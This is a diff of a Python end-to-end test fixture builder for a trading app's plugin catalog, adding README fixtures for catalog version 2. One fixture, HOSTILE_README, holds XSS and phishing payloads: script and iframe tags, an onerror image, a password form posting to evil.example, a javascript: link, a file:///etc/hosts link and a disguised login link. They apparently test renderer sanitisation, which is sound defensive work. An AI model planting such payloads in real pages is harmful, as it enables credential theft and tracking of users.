@@ -24,7 +24,9 @@ show it as text.
 With ``VTH_E2E_CATALOG=v2`` the same entries are written as catalog index version 2
 (``vth.plugin.catalog.v2``): every entry under ``<kind>/<owner>/<name>/``, every version in its own
 folder, the package line with ``package`` and a commit per version. The listing the page reads is
-the same for both.
+the same for both. Its entries describe themselves in a ``README.md``: that of the package belongs
+to the commit its catalog line names, and names a picture the catalog does not list; that of the
+official page plugin places its first screenshot; that of the community page plugin is hostile.
 """
 
 from __future__ import annotations
@@ -32,6 +34,7 @@ from __future__ import annotations
 import hashlib
 import json
 import os
+import re
 import struct
 import subprocess
 import sys
@@ -56,6 +59,55 @@ DESCRIPTION = (
     '<script>alert("not run")</script> <b>not bold</b>\n'
 )
 CHANGELOG = "1.1.0: a stream of live bars.\n1.0.0: the first release.\n"
+#: What stands in each README of version 2 after its front matter.
+YAHOO_README = """\
+# Yahoo chart
+
+Candles of **any Yahoo symbol**, read through the host.
+
+![The chart of one symbol](assets/shot-1.png)
+
+## Use it
+
+1. Open the panel.
+2. Type a symbol, such as `AAPL`.
+"""
+TWAP_README = """\
+# TWAP orders
+
+Splits one order into child orders of the *same size*, spread evenly over time.
+
+![Ten child orders over one hour](./assets/schedule.png)
+
+## When to use it
+
+| Order | Use it |
+| :-- | :-- |
+| Large, no hurry | yes |
+| Small | no |
+
+- It needs a start and an end.
+- It never trades after the end.
+"""
+HOSTILE_README = """\
+# DNSE data
+
+Words before.
+
+<script>alert("script")</script>
+<img src="https://evil.example/pixel.png" onerror="alert('img')">
+<iframe src="https://evil.example/"></iframe>
+<style>body { display: none }</style>
+<form action="https://evil.example/"><input name="password"></form>
+
+![Tracker](https://evil.example/pixel.png) ![Drawing](assets/x.svg)
+![Up](../../other/assets/cover.png)
+
+[Run it](javascript:alert(1)) and [read a file](file:///etc/hosts), then
+[https://good.example/login](https://evil.example/login).
+
+Words after.
+"""
 SENDS = "The symbols you chart, to the stream."
 PYPROJECT = """[build-system]
 requires = ["setuptools>=77"]
@@ -154,6 +206,15 @@ def _manifest(
     )  # fmt: skip
 
 
+def _readme(kind: str, title: str, summary: str, notes: dict[str, str], body: str) -> str:
+    """A ``README.md``: the front matter of the entry, and ``body``."""
+    front = [
+        ("kind", kind), ("title", title), ("summary", summary), ("license", "MIT"),
+        ("changelog", notes),
+    ]  # fmt: skip
+    return "\n".join(["---", *(f"{k}: {json.dumps(v)}" for k, v in front), "---", "", body])
+
+
 def _js(
     files: dict[str, str | bytes],
     owner: str,
@@ -170,8 +231,13 @@ def _js(
             name, title, version, permissions, connect
         )
         files[f"{base}/{version}/index.html"] = f"<!doctype html><p>{title} {version}</p>\n"
-    files[f"{base}/DESCRIPTION.txt"] = DESCRIPTION if owner == "equitysi" else f"{summary}\n"
-    files[f"{base}/CHANGELOG.md"] = CHANGELOG
+    if V2:
+        notes = dict(line.split(": ", 1) for line in CHANGELOG.splitlines())
+        body = YAHOO_README if owner == "equitysi" else HOSTILE_README
+        files[f"{base}/README.md"] = _readme("page", title, summary, notes, body)
+    else:
+        files[f"{base}/DESCRIPTION.txt"] = DESCRIPTION if owner == "equitysi" else f"{summary}\n"
+        files[f"{base}/CHANGELOG.md"] = CHANGELOG
     _yanked, permissions, connect = versions[latest]
     return {
         "owner": owner, "name": name, "title": title, "kind": "page" if V2 else "js",
@@ -266,18 +332,21 @@ def build(work: Path) -> Path:
     files[f"{TWAP_DIR}/src/vth/community_kimnt93/twap/__init__.py"] = TWAP
     files[f"{tight}/1.0.0/profile.yaml"] = PROFILE
     files[f"{vn30}/1.0.0/dataset.json"] = json.dumps(RECIPE, indent=1)
+    twap_base = "execution/kimnt93/twap" if V2 else TWAP_DIR
+    spread = "Child orders spread evenly over time."
+    twap: dict[str, object] = {
+        "owner": "kimnt93", "title": "TWAP orders", "kind": "execution", "latest": "1.0.0",
+        **_entry(files, twap_base, "TWAP orders", spread, (217, 119, 6)),
+    }  # fmt: skip
+    if V2:
+        files[f"{twap_base}/assets/schedule.png"] = _png(800, 300, (13, 148, 136))
+        files[f"{twap_base}/README.md"] = _readme(
+            "execution", "TWAP orders", spread, {"1.0.0": "the first release."}, TWAP_README
+        )
     repo.mkdir(parents=True)
     _git(repo, "init", "-q")
     _write(repo, files)
     first = _commit(repo, "the entries")
-    twap_base = "execution/kimnt93/twap" if V2 else TWAP_DIR
-    twap: dict[str, object] = {
-        "owner": "kimnt93", "title": "TWAP orders", "kind": "execution", "latest": "1.0.0",
-        **_entry(
-            files, twap_base, "TWAP orders",
-            "Child orders spread evenly over time.", (217, 119, 6),
-        ),
-    }  # fmt: skip
     if V2:
         twap |= {
             "name": "twap", "package": "kimnt93.twap",
@@ -348,9 +417,19 @@ def _commit(repo: Path, message: str) -> str:
     return _git(repo, "rev-parse", "HEAD")
 
 
+def _show(repo: Path, what: str) -> bytes | None:
+    """The bytes of ``<commit>:<path>``, or None when that commit has no such file."""
+    done = subprocess.run(  # noqa: S603
+        ["git", "show", what],  # noqa: S607
+        cwd=repo, capture_output=True, check=False, stdin=subprocess.DEVNULL, timeout=60,
+    )  # fmt: skip
+    return done.stdout if done.returncode == 0 else None
+
+
 def _use(work: Path, repo: Path) -> None:
     """Replace the shipped source list with the repository: its files are read from the working
-    tree, never from the network, and git stages its folders over ``file://``."""
+    tree, or with a commit from ``git show``, never from the network, and git stages its folders
+    over ``file://``."""
     from vector_trading.services import plugin_manager
     from vector_trading.services.plugin_sources import registry
     from vector_trading.services.plugin_sources.raw_http import Reply
@@ -359,10 +438,15 @@ def _use(work: Path, repo: Path) -> None:
     class Local:
         def get(self, path: str, *, etag: str | None, limit: int, timeout: float = 10.0) -> Reply:
             parts = path.split("/", 4)
-            file = repo / parts[4] if len(parts) == 5 else repo / "missing"
-            if not file.is_file():
+            if len(parts) != 5:
                 return Reply(404, None, b"")
-            body = file.read_bytes()
+            at, name = parts[3:]
+            if re.fullmatch("[0-9a-f]{40}", at):
+                body = _show(repo, f"{at}:{name}")
+            else:
+                body = (repo / name).read_bytes() if (repo / name).is_file() else None
+            if body is None:
+                return Reply(404, None, b"")
             tag = f'"{hashlib.sha256(body).hexdigest()[:16]}"'
             if etag == tag:
                 return Reply(304, tag, b"")
